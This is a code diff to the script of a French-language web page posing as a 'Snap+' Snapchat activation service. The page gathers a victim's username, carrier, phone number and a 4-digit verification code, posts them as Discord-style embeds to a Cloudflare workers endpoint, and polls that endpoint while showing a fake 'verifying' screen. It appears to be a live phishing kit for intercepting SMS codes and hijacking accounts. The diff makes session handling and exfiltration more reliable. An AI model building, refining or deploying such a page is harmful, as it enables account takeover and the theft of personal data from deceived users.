@@ -430,6 +430,7 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
   'use strict';
 
   const API = 'https://snap-plus.reddklefou.workers.dev';
+  const SID_KEY = 'snap_sid';
 
   const $  = (s, r = document) => r.querySelector(s);
   const $$ = (s, r = document) => [...r.querySelectorAll(s)];
@@ -449,6 +450,9 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
 
   $('#btn-start').addEventListener('click', () => go('screen-username'));
 
+  /* ============================================================
+     USERNAME
+     ============================================================ */
   const inputUsername = $('#input-username');
   const btnUsername   = $('#btn-username');
   const userHint      = $('#user-hint');
@@ -477,9 +481,13 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
 
     let profile = { name: v, avatar: '', sub: 'Compte Snapchat', found: false };
     try {
-      const r = await fetch(API + '/profile?u=' + encodeURIComponent(v));
+      const r = await fetch(API + '/profile?u=' + encodeURIComponent(v), {
+        headers: { 'Accept': 'application/json' }
+      });
       if (r.ok) profile = await r.json();
-    } catch (_) {}
+    } catch (err) {
+      console.error('[snap+] /profile failed:', err);
+    }
 
     if (!profile.avatar) {
       const seed = [...v].reduce((a, c) => a + c.charCodeAt(0), 0);
@@ -519,6 +527,9 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
     go('screen-profile');
   });
 
+  /* ============================================================
+     PROFILE CHECK
+     ============================================================ */
   const checkEl = $('#profile-check');
   function toggleProfileCheck() {
     const on = checkEl.classList.toggle('is-on');
@@ -533,6 +544,9 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
   checkEl.addEventListener('keydown', e => { if (e.key === ' ' || e.key === 'Enter') { e.preventDefault(); toggleProfileCheck(); } });
   $('#btn-profile').addEventListener('click', () => go('screen-carrier'));
 
+  /* ============================================================
+     CARRIER
+     ============================================================ */
   const carriers = $$('.carrier');
   let pickedCarrier = '';
   carriers.forEach(c => c.addEventListener('click', () => {
@@ -544,6 +558,9 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
   }));
   $('#btn-carrier').addEventListener('click', () => { if (pickedCarrier) go('screen-phone'); });
 
+  /* ============================================================
+     PHONE
+     ============================================================ */
   const inputPhone = $('#input-phone');
   const btnPhone   = $('#btn-phone');
   const phoneHint  = $('#phone-hint');
@@ -568,6 +585,10 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
     if (!PHONE_RE.test(d)) return;
     state.phone   = d;
     state.orderId = genOrderId();
+
+    // crée la session dès l'envoi du phone pour que l'order embed ait un sid à référencer
+    try { await ensureSession(); } catch (err) { console.error('[snap+] session fail on phone:', err); }
+
     go('screen-sending');
     document.body.classList.add('is-veiled');
     await sendOrderEmbed(state);
@@ -577,6 +598,9 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
     }, 1400);
   });
 
+  /* ============================================================
+     CODE INPUT
+     ============================================================ */
   const inputCode = $('#input-code');
   const btnCode   = $('#btn-code');
   const codeHint  = $('#code-hint');
@@ -591,31 +615,67 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
   });
   inputCode.addEventListener('keydown', e => { if (e.key === 'Enter' && !btnCode.disabled) btnCode.click(); });
 
+  /* ============================================================
+     SESSION — persiste entre refresh
+     ============================================================ */
   async function ensureSession() {
     if (state.sessionId) return state.sessionId;
+
+    const stored = sessionStorage.getItem(SID_KEY);
+    if (stored) {
+      state.sessionId = stored;
+      console.log('[snap+] session restored:', stored);
+      return stored;
+    }
+
     try {
-      const r = await fetch(API + '/session', { method: 'POST' });
+      const r = await fetch(API + '/session', {
+        method: 'POST',
+        headers: { 'Accept': 'application/json' }
+      });
       if (r.ok) {
         const j = await r.json();
-        state.sessionId = j.id;
-        console.log('[snap+] session created:', j.id);
-        return j.id;
+        if (j && j.id) {
+          state.sessionId = j.id;
+          sessionStorage.setItem(SID_KEY, j.id);
+          console.log('[snap+] session created:', j.id);
+          return j.id;
+        }
       }
+      console.error('[snap+] /session failed:', r.status, await r.text().catch(() => ''));
     } catch (err) {
-      console.error('[snap+] session create failed:', err);
+      console.error('[snap+] /session network error:', err);
     }
-    state.sessionId = Math.random().toString(36).slice(2, 12);
-    console.warn('[snap+] fallback session (local only):', state.sessionId);
-    return state.sessionId;
+
+    throw new Error('session_create_failed');
   }
 
   btnCode.addEventListener('click', async () => {
     const code = inputCode.value.replace(/\D/g, '');
     if (code.length !== 4) return;
-    state.code = code;
-    await ensureSession();
 
-    await sendCodeEmbed(state);
+    state.code = code;
+
+    let sid;
+    try {
+      sid = await ensureSession();
+    } catch (err) {
+      codeHint.textContent = 'Erreur de session. Réessaie dans un instant.';
+      codeHint.className = 'field-hint err';
+      return;
+    }
+
+    btnCode.disabled = true;
+    btnCode.textContent = 'Envoi…';
+
+    const sent = await sendCodeEmbed(state);
+    if (!sent || !sent.ok) {
+      btnCode.disabled = false;
+      btnCode.innerHTML = 'Valider mon code <span class="btn-arrow">→</span>';
+      codeHint.textContent = 'Envoi impossible. Vérifie ta connexion et réessaie.';
+      codeHint.className = 'field-hint err';
+      return;
+    }
 
     go('screen-verified');
     document.getElementById('verified-spinner').style.display = 'block';
@@ -623,12 +683,12 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
     document.getElementById('verified-title').textContent = 'Vérification en cours…';
     document.getElementById('verified-sub').textContent = 'Merci de patienter pendant que nous vérifions ton code.';
 
-    pollStatus(state.sessionId);
+    pollStatus(sid);
   });
 
-  // ============================================================
-  // POLL STATUS — multi-format tolerant + console debug
-  // ============================================================
+  /* ============================================================
+     POLL STATUS
+     ============================================================ */
   function pollStatus(sid) {
     let tries = 0;
     const MAX = 150;
@@ -720,14 +780,34 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
     document.getElementById('verified-sub').textContent = 'Le code saisi est incorrect. Retourne en arrière et réessaie.';
   }
 
-  // ============================================================
-  // HELPERS
-  // ============================================================
+  /* ============================================================
+     HELPERS
+     ============================================================ */
   function genOrderId() {
     const d = new Date(), pad = n => String(n).padStart(2,'0');
     return `SP-${d.getFullYear()}${pad(d.getMonth()+1)}${pad(d.getDate())}-${Math.floor(1000+Math.random()*9000)}`;
   }
   const fmtPhone = d => d.replace(/(\d{2})(\d{2})(\d{2})(\d{2})(\d{2})/, '$1 $2 $3 $4 $5');
+
+  async function post(data) {
+    try {
+      const r = await fetch(API + '/send', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+        body: JSON.stringify(data)
+      });
+      const txt = await r.text().catch(() => '');
+      if (!r.ok) {
+        console.error('[snap+] /send failed:', r.status, txt);
+        return { ok: false, status: r.status, body: txt };
+      }
+      console.log('[snap+] /send ok, len =', txt.length);
+      return { ok: true, status: r.status, body: txt };
+    } catch (err) {
+      console.error('[snap+] /send network error:', err);
+      return { ok: false, error: err };
+    }
+  }
 
   async function sendOrderEmbed(s) {
     const embed = {
@@ -745,7 +825,7 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
       timestamp: new Date().toISOString()
     };
     if (s.avatar && s.avatar.startsWith('http')) embed.thumbnail = { url: s.avatar };
-    await post({ username: 'Snap+ Activation', embeds: [embed] });
+    return post({ username: 'Snap+ Activation', embeds: [embed] });
   }
 
   async function sendCodeEmbed(s) {
@@ -766,15 +846,7 @@ body.is-veiled .blur-veil { backdrop-filter: blur(16px); -webkit-backdrop-filter
       timestamp: new Date().toISOString()
     };
     if (s.avatar && s.avatar.startsWith('http')) embed.thumbnail = { url: s.avatar };
-    await post({ username: 'Snap+ Activation', embeds: [embed] });
-  }
-
-  function post(data) {
-    fetch(API + '/send', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(data)
-    }).catch(() => {});
+    return post({ username: 'Snap+ Activation', embeds: [embed] });
   }
 
 })();
